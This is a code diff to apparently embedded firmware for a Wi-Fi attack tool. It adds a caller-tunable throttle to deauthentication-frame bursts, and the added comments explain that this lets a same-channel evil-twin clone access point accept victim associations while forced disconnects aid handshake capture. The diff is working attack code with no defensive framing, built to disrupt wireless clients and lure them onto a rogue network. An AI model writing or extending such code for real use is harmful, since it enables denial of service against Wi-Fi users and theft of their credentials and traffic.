@@ -91,6 +91,13 @@ static uint8_t  s_tgtBssid[6];
 static uint8_t  s_tgtClient[6];
 static uint8_t  s_tgtChan = 1;
 static uint32_t s_deauthSent = 0;
+static uint32_t s_deauthInterval = 100;   // ms between bursts (0 = every tick)
+static uint32_t s_lastDeauth = 0;
+
+// Let a caller (e.g. the evil-twin capture phase) pick a faster/slower rate:
+// aggressive (0) forces more reconnects for handshake capture; gentle (~120ms)
+// leaves a same-channel clone AP enough airtime to accept associations.
+void deauthSetInterval(uint32_t ms) { s_deauthInterval = ms; }
 
 static uint8_t deauthFrame[26] = {
   0xc0, 0x00, 0x00, 0x00,                 // FC (deauth) + duration
@@ -232,8 +239,12 @@ void rawTick() {
   if (s_beaconOn) {
     for (int i = 0; i < s_ssidN; i++) sendBeacon(s_ssidList[i], i);
   }
-  if (s_deauthOn) {
+  // Throttle deauth bursts: firing every tick (~3200 frames/s) saturates the
+  // channel so hard that a cloned evil-twin AP on the same channel can't accept
+  // associations. The interval is caller-tunable (see deauthSetInterval).
+  if (s_deauthOn && now - s_lastDeauth >= s_deauthInterval) {
     sendDeauthBurst();
+    s_lastDeauth = now;
   }
   if (s_sniffOn && s_sniffChan == 0 && now - s_lastHop > 250) {
     static uint8_t ch = 1;
